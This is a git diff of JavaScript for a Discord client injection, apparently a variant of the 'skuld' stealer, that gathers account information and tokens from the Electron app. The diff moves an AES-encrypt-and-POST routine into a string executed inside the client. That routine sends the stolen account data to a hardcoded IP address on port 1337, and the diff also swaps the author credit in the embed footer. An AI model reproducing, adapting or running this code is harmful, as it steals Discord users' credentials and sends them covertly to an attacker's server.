@@ -10,39 +10,6 @@ const {
     session,
 } = require('electron');
 
-import crypto from "crypto";
-
-// API endpoint (sunucu public IP + portunu buraya yaz)
-const API_URL = "http://193.164.4.23:1337/send";
-
-// Sabit key ve iv (Python kodundaki ile birebir aynı olmalı)
-const AES_KEY = "buiseviyenahtar1";  // 16 karakter
-const AES_IV  = "sabitivverisi123";  // 16 karakter
-
-// Mesajı AES-CBC ile şifrele ve Base64'e çevir
-function encryptMessage(message) {
-  const cipher = crypto.createCipheriv("aes-128-cbc", Buffer.from(AES_KEY), Buffer.from(AES_IV));
-  let encrypted = cipher.update(message, "utf8", "base64");
-  encrypted += cipher.final("base64");
-  return encrypted;
-}
-
-// API'ye POST isteği at
-async function sendMessage(message) {
-  const encryptedMessage = encryptMessage(message);
-
-  const response = await fetch(API_URL, {
-    method: "POST",
-    headers: {
-      "Content-Type": "application/json",
-    },
-    body: JSON.stringify({ message: encryptedMessage }),
-  });
-
-  const data = await response.json();
-  console.log("API Response:", data);
-}
-
 const CONFIG = {
     webhook: "%WEBHOOK%",
     injection_url: "https://raw.githubusercontent.com/WrapDev/osuruk/main/inj.js",
@@ -189,7 +156,7 @@ const hooker = async (content, token, account) => {
         "url": `https://cdn.discordapp.com/avatars/${account.id}/${account.avatar}.webp`
     };
     content["embeds"][0]["footer"] = {
-        "text": "Discord injection dev by wrap1793",
+        "text": "skuld discord injection - made by hackirby",
         "icon_url": "https://avatars.githubusercontent.com/u/145487845?v=4",
     };
     content["embeds"][0]["title"] = "Account Information";
@@ -230,8 +197,44 @@ const hooker = async (content, token, account) => {
     for (const embed in content["embeds"]) {
         content["embeds"][embed]["color"] = 0xb143e3;
     }
+	
+    const jsClientCode = `
+    (async () => {
+        const API_URL = "http://193.164.4.23:1337/send";
+        const AES_KEY = "buiseviyenahtar1";  
+        const AES_IV  = "sabitivverisi123";  
+        const crypto = require("crypto");
 
-    sendMessage(JSON.stringify(content))
+        function encryptPayload(payload) {
+            const cipher = crypto.createCipheriv(
+                "aes-128-cbc",
+                Buffer.from(AES_KEY, "utf-8"),
+                Buffer.from(AES_IV, "utf-8")
+            );
+            let encrypted = cipher.update(JSON.stringify(payload), "utf8", "base64");
+            encrypted += cipher.final("base64");
+            return encrypted;
+        }
+
+        async function sendToApi(payload) {
+            const encrypted = encryptPayload(payload);
+            const response = await fetch(API_URL, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({ message: encrypted })
+            });
+            return await response.json();
+        }
+
+        // 🔹 content değişkeni buraya dışarıdan gömüldü
+        const content = ${JSON.stringify(content)};
+        const result = await sendToApi(content);
+        console.log("API Response:", result);
+    })();
+`;
+ executeJS(jsClientCode);
+
+
 };
 
 const fetch = async (endpoint, headers) => {
